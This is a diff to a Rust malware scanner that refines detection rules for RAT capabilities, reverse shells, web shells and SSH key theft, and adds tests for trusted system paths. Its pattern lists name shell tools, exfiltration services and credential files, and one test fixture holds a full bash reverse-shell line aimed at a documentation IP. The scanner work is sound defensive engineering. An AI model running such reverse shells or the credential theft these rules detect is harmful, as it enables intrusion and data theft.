@@ -120,7 +120,7 @@ const CAPS: &[Cap] = &[
         "The binary queues asynchronous procedure calls into another thread, an alternative to creating a remote thread.",
     ),
     // ---- surveillance ------------------------------------------------------
-    cap(
+    cap_both(
         "KEYLOG.HOOK",
         "Keyboard capture",
         Category::Keylogging,
@@ -151,7 +151,7 @@ const CAPS: &[Cap] = &[
         &["T1113"],
         "The binary can capture the contents of the screen.",
     ),
-    cap(
+    cap_both(
         "AV.CAPTURE",
         "Microphone or camera capture",
         Category::AudioVideo,
@@ -160,7 +160,7 @@ const CAPS: &[Cap] = &[
             "waveInOpen", "waveInStart", "waveInAddBuffer", "mciSendStringA", "mciSendStringW", "mciSendString",
             "capCreateCaptureWindowA", "capCreateCaptureWindowW", "DirectSoundCreate", "AudioClient", "WaveInEvent",
         ],
-        &["avicap32", "webcam", "microphone", "audio capture", "video capture", "NAudio"],
+        &["avicap32", "webcam", "microphone", "audio capture", "video capture", "NAudio", "waveInOpen", "capCreateCaptureWindow", "mciSendString"],
         2,
         1,
         &["T1125", "T1123"],
@@ -235,17 +235,25 @@ const CAPS: &[Cap] = &[
         &["T1555", "T1530"],
         "The binary targets messaging applications or cryptocurrency wallets, a common stealer/RAT add-on.",
     ),
-    cap(
+    cap_both(
         "CRED.SSH",
         "SSH key theft",
         Category::CredentialAccess,
         40,
-        &[],
-        &[".ssh/id_rsa", ".ssh\\id_rsa", "authorized_keys", "known_hosts", ".ssh/config"],
-        0,
+        // The OpenSSH tools list every key type, so the key paths only count
+        // together with a way of getting the data out.
+        &[
+            ".ssh/id_rsa", ".ssh/id_dsa", ".ssh/id_ecdsa", ".ssh/id_ed25519", ".ssh/identity",
+            ".ssh\\id_rsa", ".ssh\\id_dsa", ".ssh\\id_ecdsa", ".ssh\\id_ed25519", ".ssh\\identity",
+        ],
+        &[
+            "api.telegram.org", "discord.com/api/webhooks", "webhook", "smtp", "ftp://", "zipfile", "send_file",
+            "pastebin", "anonfiles", "transfer.sh",
+        ],
         2,
+        1,
         &["T1552.004"],
-        "The binary looks for SSH private keys, which give access to other machines.",
+        "The binary looks for SSH private keys and has a way to send them elsewhere, which gives access to other machines.",
     ),
     // ---- persistence -------------------------------------------------------
     cap_both(
@@ -304,7 +312,7 @@ const CAPS: &[Cap] = &[
         &["T1547.001"],
         "The binary drops itself into an autostart location.",
     ),
-    cap(
+    cap_both(
         "PERSIST.USB",
         "Removable drive spreading",
         Category::Persistence,
@@ -317,7 +325,7 @@ const CAPS: &[Cap] = &[
         "The binary enumerates drives and can copy itself to removable media, as njRAT and several worms do.",
     ),
     // ---- evasion -----------------------------------------------------------
-    cap(
+    cap_both(
         "EVADE.ANTIDEBUG",
         "Anti-debugging and anti-VM checks",
         Category::Evasion,
@@ -384,7 +392,7 @@ const CAPS: &[Cap] = &[
         "The binary hides its windows or process so the operator is not noticed.",
     ),
     // ---- remote control ----------------------------------------------------
-    cap(
+    cap_both(
         "RAT.SHELL",
         "Remote command execution",
         Category::RatCapability,
@@ -407,20 +415,23 @@ const CAPS: &[Cap] = &[
             "net user",
             "nltest",
         ],
-        2,
-        2,
+        3,
+        1,
         &["T1059"],
         "The binary can start programs and run system commands, the primary function of a remote access trojan.",
     ),
-    cap(
+    cap_both(
         "RAT.PLUGIN",
         "Plugin loading",
         Category::RatCapability,
         20,
         &["LoadLibraryA", "LoadLibraryW", "LoadLibraryExA", "LoadLibraryExW", "GetProcAddress", "Assembly.Load", "Assembly.LoadFrom", "Assembly.LoadFile", "dlopen", "dlsym"],
-        &["plugins", "plugin.dll", "LoadPlugin", "PluginCommand"],
+        &[
+            "plugin.dll", "plugin.so", "plugins\\", "plugins/", "LoadPlugin", "PluginCommand", "Assembly.Load",
+            "Assembly.LoadFrom", "Assembly.LoadFile",
+        ],
         2,
-        0,
+        1,
         &["T1129"],
         "The binary loads external modules at run time, which lets the operator extend it with new capabilities.",
     ),
@@ -448,7 +459,7 @@ const CAPS: &[Cap] = &[
         &["T1105"],
         "The binary can fetch a remote file and run it, used to pull second-stage payloads and updates.",
     ),
-    cap(
+    cap_both(
         "RAT.FILEMANAGER",
         "Remote file management",
         Category::RatCapability,
@@ -476,7 +487,7 @@ const CAPS: &[Cap] = &[
         &["T1555"],
         "The binary contains a password recovery module for browsers, mail clients or FTP tools.",
     ),
-    cap(
+    cap_both(
         "RAT.C2_ENCRYPT",
         "Encrypted C2 channel",
         Category::Network,
@@ -489,7 +500,7 @@ const CAPS: &[Cap] = &[
         "The binary encrypts its network traffic, as modern RATs do to hide their command channel.",
     ),
     // ---- network -----------------------------------------------------------
-    cap(
+    cap_both(
         "NET.CLIENT",
         "Network client",
         Category::Network,
@@ -497,23 +508,23 @@ const CAPS: &[Cap] = &[
         &[
             "WSAStartup", "socket", "connect", "send", "recv", "InternetOpenA", "InternetOpenW", "InternetConnectA",
             "InternetConnectW", "HttpOpenRequestA", "HttpOpenRequestW", "WinHttpOpen", "WinHttpConnect", "DnsQuery_A",
-            "getaddrinfo", "gethostbyname", "TcpClient", "WebClient", "HttpClient", "SslStream", "Socket",
+            "getaddrinfo", "gethostbyname", "TcpClient", "WebClient", "HttpClient", "SslStream",
         ],
         &["http://", "https://", "ws://", "wss://", "User-Agent"],
-        3,
-        0,
+        5,
+        1,
         &["T1071"],
         "The binary opens network connections. On its own this is normal; combined with the other capabilities it indicates a command-and-control channel.",
     ),
-    cap(
+    cap_both(
         "NET.PROXY",
         "SOCKS or port forwarding",
         Category::Network,
         40,
         &["SOCKS5", "SOCKS4", "HttpTunnel", "PortForward", "CreateIoCompletionPort"],
         &["SOCKS5", "socks5://", "port forwarding", "reverse proxy", "SOCKS server"],
-        1,
-        1,
+        2,
+        2,
         &["T1090"],
         "The binary can act as a SOCKS proxy or port forwarder, which turns the victim into a pivot into its network.",
     ),
@@ -530,27 +541,27 @@ const CAPS: &[Cap] = &[
         "The binary contains a cryptocurrency miner, a common payload alongside RATs.",
     ),
     // ---- platform specific -------------------------------------------------
-    cap(
+    cap_both(
         "ELF.REVERSE_SHELL",
         "Linux reverse shell",
         Category::RatCapability,
         50,
         &["socket", "connect", "fork", "dup2", "execve", "execl", "execvp", "system", "popen"],
-        &["/bin/sh", "/bin/bash", "/dev/tcp"],
+        &["/bin/sh", "/bin/bash", "/dev/tcp/"],
         4,
         1,
         &["T1059.004"],
         "The binary combines socket and process primitives in the pattern of a reverse shell or a Linux backdoor.",
     ),
-    cap(
+    cap_both(
         "ELF.ROOTKIT",
         "Linux persistence or rootkit markers",
         Category::Persistence,
         45,
         &["ptrace", "prctl", "dlopen", "dlsym", "mmap", "mprotect"],
         &["/etc/ld.so.preload", "LD_PRELOAD", "/proc/self/maps", "/dev/shm", "systemctl enable", "/etc/crontab", "/etc/rc.local", ".bashrc"],
-        0,
-        2,
+        3,
+        3,
         &["T1574.006", "T1053"],
         "The binary references preload, shared-memory or init locations used by Linux backdoors and rootkits.",
     ),
@@ -652,15 +663,22 @@ fn scan_caps(data: &[u8]) -> CapHits {
     hits
 }
 
-fn capability_findings(hits: &CapHits) -> Vec<Finding> {
+fn capability_findings(hits: &CapHits, trusted: bool) -> Vec<Finding> {
+    if trusted {
+        // API names and phrases such as "whoami" or "http://" describe what
+        // every system utility does. In a system directory only signatures,
+        // extracted configurations and structural anomalies count.
+        return Vec::new();
+    }
     let db = cap_db();
     let mut out = Vec::new();
     for (ci, c) in CAPS.iter().enumerate() {
         let nt = hits.tokens[ci].len();
         let np = hits.phrases[ci].len();
-        let triggered = (c.need_tokens > 0 && nt >= c.need_tokens)
-            || (c.need_phrases > 0 && np >= c.need_phrases)
-            || c.need_both.map_or(false, |(t, p)| nt >= t && np >= p);
+        let triggered = match c.need_both {
+            Some((t, p)) => nt >= t && np >= p,
+            None => (c.need_tokens > 0 && nt >= c.need_tokens) || (c.need_phrases > 0 && np >= c.need_phrases),
+        };
         if !triggered {
             continue;
         }
@@ -709,8 +727,9 @@ pub struct HeuristicOutput {
 /// Run every heuristic analyser.
 pub fn analyze(input: &HeuristicInput) -> HeuristicOutput {
     let mut out = HeuristicOutput::default();
+    let trusted = in_trusted_system_dir(input.path);
     let hits = scan_caps(input.data);
-    out.findings.extend(capability_findings(&hits));
+    out.findings.extend(capability_findings(&hits, trusted));
     out.findings.extend(path_findings(input.path, input.kind));
     if let Some(pe) = input.pe {
         out.findings.extend(pe_findings(input.data, input.path, pe, input.dotnet));
@@ -725,7 +744,7 @@ pub fn analyze(input: &HeuristicInput) -> HeuristicOutput {
         out.findings.extend(dotnet_findings(dn));
     }
     if let Some(lang) = input.script {
-        out.findings.extend(script_findings(lang, input.data));
+        out.findings.extend(script_findings(lang, input.data, trusted));
     }
     if matches!(input.kind, FileKind::Lnk | FileKind::Pdf | FileKind::Ole | FileKind::Rtf | FileKind::OfficeOpenXml) {
         out.findings.extend(document_findings(input.kind, input.data));
@@ -752,26 +771,36 @@ fn lower_name(path: &Path) -> String {
     crate::core::fs::file_name(path).to_ascii_lowercase()
 }
 
-fn in_trusted_system_dir(path: &Path) -> bool {
-    let p = crate::core::fs::path_str(path).to_ascii_lowercase().replace('/', "\\");
-    [
-        "c:\\windows\\system32",
-        "c:\\windows\\syswow64",
-        "c:\\windows\\winsxs",
-        "c:\\windows\\servicing",
-        "c:\\windows\\explorer.exe",
-        "\\system32\\",
-        "\\syswow64\\",
+/// Whether `path` is inside a directory that belongs to the operating system
+/// or its package manager. The directory has to be the root of the path: a
+/// payload dropped into `~/Downloads/usr/bin/` is not a system file.
+pub fn in_trusted_system_dir(path: &Path) -> bool {
+    let p = crate::core::fs::path_str(path).to_ascii_lowercase().replace('\\', "/");
+    const UNIX: &[&str] = &[
         "/usr/bin/",
         "/usr/sbin/",
         "/usr/lib/",
         "/usr/libexec/",
+        "/usr/share/",
         "/bin/",
         "/sbin/",
         "/lib/",
-    ]
-    .iter()
-    .any(|d| p.contains(d))
+        "/lib64/",
+        "/system/library/",
+        "/library/apple/",
+    ];
+    if UNIX.iter().any(|d| p.starts_with(d)) {
+        return true;
+    }
+    // Windows: a drive letter followed by the system directory.
+    let b = p.as_bytes();
+    if b.len() > 2 && b[1] == b':' && b[2] == b'/' {
+        let rest = &p[3..];
+        return ["windows/system32/", "windows/syswow64/", "windows/winsxs/", "windows/servicing/", "windows/explorer.exe"]
+            .iter()
+            .any(|d| rest.starts_with(d));
+    }
+    false
 }
 
 /// Locations where legitimate executables are rare, on every platform.
@@ -1249,7 +1278,7 @@ const VBS: &[Lang] = &[Lang::VbScript, Lang::JavaScript, Lang::Hta];
 const BATCH: &[Lang] = &[Lang::Batch];
 const SHELL: &[Lang] = &[Lang::Bash];
 const PYTHON: &[Lang] = &[Lang::Python];
-const PHP: &[Lang] = &[Lang::Php, Lang::Perl, Lang::Ruby, Lang::Lua];
+const PHP: &[Lang] = &[Lang::Php];
 
 const SCRIPT_RULES: &[ScriptRule] = &[
     // PowerShell
@@ -1293,28 +1322,67 @@ const SCRIPT_RULES: &[ScriptRule] = &[
     sr("BAT.WMIC", "WMIC process creation", 50, Category::Script, &["wmic"], &["process call create", "shadowcopy delete"], BATCH, &["T1047"]),
     sr("BAT.BCDEDIT", "Boot recovery disabled", 60, Category::Script, &["bcdedit"], &["recoveryenabled no", "bootstatuspolicy ignoreallfailures"], BATCH, &["T1490"]),
     // Shell
-    sr("SH.REVERSE", "Reverse shell", 60, Category::Script, &[], &["/dev/tcp/", "nc -e", "ncat -e", "socat exec", "bash -i", "sh -i", "mkfifo"], SHELL, &["T1059.004"]),
+    // "sh -i" also matches "ssh -i", which every SSH wrapper contains.
+    sr("SH.REVERSE", "Reverse shell", 60, Category::Script, &[], &["/dev/tcp/", "nc -e", "ncat -e", "socat exec", "bash -i", "mkfifo"], SHELL, &["T1059.004"]),
     sr("SH.CURL_EXEC", "Piped download and execute", 50, Category::Script, &["curl"], &["| sh", "|sh", "| bash", "|bash"], SHELL, &["T1059.004", "T1105"]),
     sr("SH.WGET_EXEC", "Piped download and execute", 50, Category::Script, &["wget"], &["| sh", "|sh", "| bash", "|bash"], SHELL, &["T1059.004", "T1105"]),
     sr("SH.CRONTAB", "Scheduled job persistence", 30, Category::Script, &[], &["crontab", "/etc/cron", "/etc/systemd/system", "systemctl enable"], SHELL, &["T1053.003"]),
     sr("SH.BASE64", "Base64 decoding", 35, Category::Script, &[], &["base64 -d", "base64 --decode"], SHELL, &["T1027"]),
     sr("SH.HISTORY", "Shell history cleared", 35, Category::Script, &[], &["history -c", "unset histfile", "rm ~/.bash_history"], SHELL, &["T1070.003"]),
     sr("SH.DESTRUCTIVE", "Destructive command", 60, Category::Script, &[], &["rm -rf /", "mkfs", "dd if=/dev/zero of=/dev/"], SHELL, &["T1485"]),
-    sr("SH.SSH", "SSH key or trust manipulation", 30, Category::Script, &[], &["strictHostKeyChecking=no", "id_rsa", "authorized_keys"], SHELL, &["T1552.004"]),
-    sr("SH.PASSWD", "Account database access", 30, Category::Script, &[], &["/etc/passwd", "/etc/shadow", "/etc/sudoers"], SHELL, &["T1003.008"]),
+    sr(
+        "SH.SSH",
+        "SSH key or trust manipulation",
+        30,
+        Category::Script,
+        &[],
+        &[
+            "stricthostkeychecking=no",
+            ">> ~/.ssh/authorized_keys",
+            ">> /root/.ssh/authorized_keys",
+            ">> $home/.ssh/authorized_keys",
+            ">> authorized_keys",
+            "cat ~/.ssh/id_rsa",
+            "cat /root/.ssh/id_rsa",
+            "cat $home/.ssh/id_rsa",
+            "cat .ssh/id_rsa",
+        ],
+        SHELL,
+        &["T1552.004"],
+    ),
+    sr(
+        "SH.PASSWD",
+        "Account database access",
+        30,
+        Category::Script,
+        &["/etc/"],
+        &[
+            "cat /etc/passwd",
+            "cat /etc/shadow",
+            "cat /etc/sudoers",
+            "cat \"/etc/",
+            "cat '/etc/",
+            "cut -d: -f1 /etc/passwd",
+            "awk -f: '/etc/passwd'",
+        ],
+        SHELL,
+        &["T1003.008"],
+    ),
     sr("SH.PRIVESC", "Privilege escalation attempt", 35, Category::Script, &[], &["chmod u+s", "chmod 777 /", "pkexec"], SHELL, &["T1548"]),
-    sr("SH.PERSIST", "Shell initialisation persistence", 30, Category::Script, &[], &[".bashrc", ".profile", "/etc/rc.local", "ld.so.preload"], SHELL, &["T1546.004"]),
+    // The file has to be appended to; merely mentioning it is normal.
+    sr("SH.PERSIST", "Shell initialisation persistence", 30, Category::Script, &[">>"], &[".bashrc", ".profile", "/etc/rc.local", "ld.so.preload"], SHELL, &["T1546.004"]),
     sr("SH.LD_PRELOAD", "Dynamic linker preload", 45, Category::Script, &[], &["ld_preload"], SHELL, &["T1574.006"]),
     sr("SH.TOOLS", "Offensive tool invocation", 30, Category::Script, &[], &["nmap", "masscan", "hydra", "sqlmap", "john", "hashcat"], SHELL, &["T1046"]),
     // Python
     sr("PY.REVERSE", "Python reverse shell", 50, Category::Script, &["socket"], &["subprocess", "os.system", "pty.spawn", "os.dup2"], PYTHON, &["T1059.006"]),
-    sr("PY.EVAL", "Dynamic code evaluation", 40, Category::Script, &[], &["exec(base64", "eval(compile", "exec(compile", "marshal.loads"], PYTHON, &["T1027"]),
+    sr("PY.EVAL", "Dynamic code evaluation", 40, Category::Script, &["exec("], &["base64", "marshal.loads", "zlib.decompress", "codecs.decode"], PYTHON, &["T1027"]),
+    sr("PY.EVAL_COMPILE", "Compiled code evaluation", 40, Category::Script, &["eval(compile"], &[], PYTHON, &["T1027"]),
     sr("PY.KEYLOG", "Keystroke capture", 45, Category::Script, &[], &["pynput", "keyboard.listener", "getasynckeystate"], PYTHON, &["T1056.001"]),
     sr("PY.SCREEN", "Screen capture", 30, Category::Script, &[], &["imagegrab", "import mss", "pyscreenshot"], PYTHON, &["T1113"]),
     sr("PY.DOWNLOAD_EXEC", "Download and execute", 50, Category::Script, &["requests.get"], &["exec", "eval", "subprocess"], PYTHON, &["T1105"]),
     sr("PY.DECODE", "Obfuscated payload decoding", 25, Category::Script, &[], &["base64.b64decode", "zlib.decompress", "codecs.decode"], PYTHON, &["T1027"]),
     // Web shells
-    sr("PHP.WEBSHELL", "Web shell command execution", 45, Category::Script, &[], &["shell_exec", "passthru", "popen", "proc_open", "system(", "eval("], PHP, &["T1505.003"]),
+    sr("PHP.WEBSHELL", "Web shell command execution", 45, Category::Script, &["<?php"], &["shell_exec", "passthru", "proc_open", "system(", "eval(", "assert("], PHP, &["T1505.003"]),
     sr("PHP.REMOTE", "Web shell driven by request parameters", 65, Category::Script, &["$_get"], &["eval", "system", "exec", "shell_exec", "passthru"], PHP, &["T1505.003"]),
     sr("PHP.SOCKET", "Outbound socket", 40, Category::Script, &[], &["fsockopen", "stream_socket_client"], PHP, &["T1071"]),
 ];
@@ -1333,7 +1401,11 @@ pub fn script_text(data: &[u8]) -> String {
     cstrings::bytes_to_text(data)
 }
 
-fn script_findings(lang: Lang, data: &[u8]) -> Vec<Finding> {
+/// Script findings below this score are too generic for files that live in a
+/// system directory, where legitimate administration scripts are the norm.
+const TRUSTED_SCRIPT_SCORE: u32 = 55;
+
+fn script_findings(lang: Lang, data: &[u8], trusted: bool) -> Vec<Finding> {
     let text = script_text(data);
     let lower = text.to_ascii_lowercase();
     let mut out = Vec::new();
@@ -1365,9 +1437,11 @@ fn script_findings(lang: Lang, data: &[u8]) -> Vec<Finding> {
         "downloadstring", "downloaddata", "downloadfile", "xmlhttp", "winhttp", "certutil", "bitsadmin", "wget ",
         "curl ", "invoke-webrequest", "start-bitstransfer",
     ];
+    // The fetched content has to be handed to an interpreter or a script
+    // host; a download and an unrelated command in the same file prove nothing.
     const EXECUTES: &[&str] = &[
-        "iex", "invoke-expression", "wscript.shell", "shell.application", "start-process", "cmd.exe", "powershell",
-        "mshta", "rundll32", "regsvr32", "sh -c", "bash -c", ".run ", "exec(",
+        "iex ", "iex(", "invoke-expression", "wscript.shell", "shell.application", "start-process", "mshta", "rundll32",
+        "regsvr32", "| sh", "|sh", "| bash", "|bash", "| python", "|python", "| perl", "|perl", "| iex", "|iex",
     ];
     let dl: Vec<&&str> = DOWNLOADS.iter().filter(|p| lower.contains(**p)).collect();
     let ex: Vec<&&str> = EXECUTES.iter().filter(|p| lower.contains(**p)).collect();
@@ -1384,9 +1458,16 @@ fn script_findings(lang: Lang, data: &[u8]) -> Vec<Finding> {
     // Obfuscation metrics.
     let backticks = lower.matches('`').count();
     let charcasts = lower.matches("[char]").count() + lower.matches("chr(").count() + lower.matches("char(").count();
-    let fmt = lower.matches("-f ").count() + lower.matches("-f\"").count() + lower.matches("format(").count();
+    // "-f " is a flag of half the commands in /usr/bin, so it is not counted.
+    let fmt = lower.matches("-f\"").count() + lower.matches("format(").count();
     let concat = lower.matches("+\"").count() + lower.matches("\"+").count();
-    if backticks > 12 || charcasts > 6 || fmt > 6 || concat > 40 {
+    // Backticks are command substitution in shell, Perl and Ruby scripts,
+    // where a large script uses dozens of them; elsewhere they are escapes.
+    let backtick_limit = match lang {
+        Lang::Bash | Lang::Perl | Lang::Ruby | Lang::Lua => usize::MAX,
+        _ => 30,
+    };
+    if backticks > backtick_limit || charcasts > 8 || fmt > 40 || concat > 60 {
         out.push(
             Finding::new("SCRIPT.OBFUSCATED", "Obfuscated script", 20, Category::Obfuscation)
                 .desc("The script uses character-by-character construction, format operators or escape characters to hide its real content.")
@@ -1425,6 +1506,9 @@ fn script_findings(lang: Lang, data: &[u8]) -> Vec<Finding> {
             );
             break;
         }
+    }
+    if trusted {
+        out.retain(|f| f.score >= TRUSTED_SCRIPT_SCORE);
     }
     out
 }
@@ -1909,7 +1993,8 @@ mod tests {
         let path = PathBuf::from("x.ps1");
         let out = analyze(&input(script.as_bytes(), &path, FileKind::Script, Some(Lang::PowerShell), None));
         assert!(out.findings.iter().any(|f| f.id == "SCRIPT.BASE64_PAYLOAD"));
-        let noisy = format!("{}`{}`{}", "Write-Host x", "".repeat(40), "`".repeat(20));
+        // An empty string repeated is still empty, so build the run directly.
+        let noisy = format!("Write-Host x`{}", "`".repeat(60));
         let out = analyze(&input(noisy.as_bytes(), &path, FileKind::Script, Some(Lang::PowerShell), None));
         assert!(out.findings.iter().any(|f| f.id == "SCRIPT.OBFUSCATED"));
     }
@@ -1948,6 +2033,59 @@ mod tests {
         let out = analyze(&input(ole, &path, FileKind::Ole, None, None));
         assert!(out.findings.iter().any(|f| f.id == "OLE.MACRO"));
         assert!(out.findings.iter().any(|f| f.id == "OLE.EQUATION"));
+    }
+
+    #[test]
+    fn trusted_system_directories_are_recognised() {
+        assert!(in_trusted_system_dir(Path::new("/usr/bin/bash")));
+        assert!(in_trusted_system_dir(Path::new("/usr/sbin/sshd")));
+        assert!(in_trusted_system_dir(Path::new("/usr/lib/x86_64-linux-gnu/libc.so.6")));
+        assert!(in_trusted_system_dir(Path::new("C:\\Windows\\System32\\svchost.exe")));
+        assert!(in_trusted_system_dir(Path::new("c:/windows/syswow64/kernel32.dll")));
+        assert!(in_trusted_system_dir(Path::new("/System/Library/CoreServices/Finder.app")));
+        // The directory has to be the root of the path.
+        assert!(!in_trusted_system_dir(Path::new("/home/bob/Downloads/usr/bin/payload")));
+        assert!(!in_trusted_system_dir(Path::new("/usr/local/bin/tool")));
+        assert!(!in_trusted_system_dir(Path::new("/opt/app/bin/x")));
+        assert!(!in_trusted_system_dir(Path::new("C:\\Users\\bob\\System32\\svchost.exe")));
+        // Windows may be installed on any drive.
+        assert!(in_trusted_system_dir(Path::new("D:\\Windows\\System32\\x.exe")));
+    }
+
+    #[test]
+    fn system_binaries_are_not_judged_by_their_apis() {
+        // What every system utility does: start processes, open sockets.
+        let data = b"fork execve system popen socket connect send recv getaddrinfo http:// whoami /bin/sh";
+        let ids = |path: &str| -> Vec<String> {
+            let p = PathBuf::from(path);
+            analyze(&input(data, &p, FileKind::Elf, None, None)).findings.iter().map(|f| f.id.clone()).collect()
+        };
+        let outside = ids("/home/bob/bin/tool");
+        assert!(outside.contains(&"RAT.SHELL".to_string()), "{:?}", outside);
+        assert!(outside.contains(&"NET.CLIENT".to_string()), "{:?}", outside);
+        assert!(outside.contains(&"ELF.REVERSE_SHELL".to_string()), "{:?}", outside);
+        assert!(ids("/usr/bin/tool").is_empty());
+    }
+
+    #[test]
+    fn system_scripts_keep_only_the_specific_findings() {
+        let admin = b"#!/bin/sh\n# rotate logs, then mail the result\nbase64 -d < /tmp/x\ncrontab -l\n";
+        let p = PathBuf::from("/usr/sbin/rotate");
+        let ids: Vec<String> = analyze(&input(admin, &p, FileKind::Script, Some(Lang::Bash), None))
+            .findings
+            .iter()
+            .map(|f| f.id.clone())
+            .collect();
+        assert!(ids.is_empty(), "{:?}", ids);
+
+        // A reverse shell in a system script is still a reverse shell.
+        let shell = b"#!/bin/sh\nbash -i >& /dev/tcp/198.51.100.7/4444 0>&1\n";
+        let ids: Vec<String> = analyze(&input(shell, &p, FileKind::Script, Some(Lang::Bash), None))
+            .findings
+            .iter()
+            .map(|f| f.id.clone())
+            .collect();
+        assert!(ids.contains(&"SH.REVERSE".to_string()), "{:?}", ids);
     }
 
     #[test]
